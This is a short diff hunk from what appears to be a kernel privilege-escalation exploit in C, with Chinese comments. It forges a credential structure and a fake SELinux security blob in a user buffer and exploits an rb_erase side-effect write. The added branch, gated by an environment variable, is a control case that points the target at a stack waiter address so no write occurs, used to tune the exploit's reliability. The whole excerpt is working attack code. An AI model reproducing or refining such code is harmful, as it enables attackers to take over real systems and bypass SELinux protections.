@@ -2855,7 +2855,13 @@ static void stamp_waiter(void)
              * 且 fake tss 不能落在 0xE0..0x13F（那是 A577 清零区）⇒ 放 buf+0xF0。
              *   · 写入值 = 可写页地址（buf 起点）⇒ rb_erase 的 +0x88/+0x94 副作用都在我们页内；
              *   · cred->security 指向页内 tss{sid=1} ⇒ SELinux 不会因 NULL 打死 mark()。*/
-            if (getenv("G12_FAKE_CRED_LOW")) {
+            if (getenv("G12_PC_WAITER")) {   /* ★A627: 对照组 —— pc 设成 waiter 自身地址。
+                                              * chain 的 +0x31c 判断 pc==node ⇒ 跳过 erase ⇒ 完全不写。
+                                              * 用途：同样的落地概率但不产生写入，用于排除"落地但没写"。 */
+                *(uint64_t *)(buf + 0x80) = (uint64_t)(g_stack_base + g_waiter_off);
+                { char _cbA[128]; snprintf(_cbA, sizeof _cbA, "pc-waiter waiter=%llx (no erase)",
+                    (unsigned long long)(g_stack_base + g_waiter_off)); mark(_cbA); }
+            } else if (getenv("G12_FAKE_CRED_LOW")) {
                 uint64_t _fakec = _bufa;
                 int _q;
                 for (_q = 0x04; _q < 0x28; _q += 4) *(uint32_t *)(buf + _q) = 0;
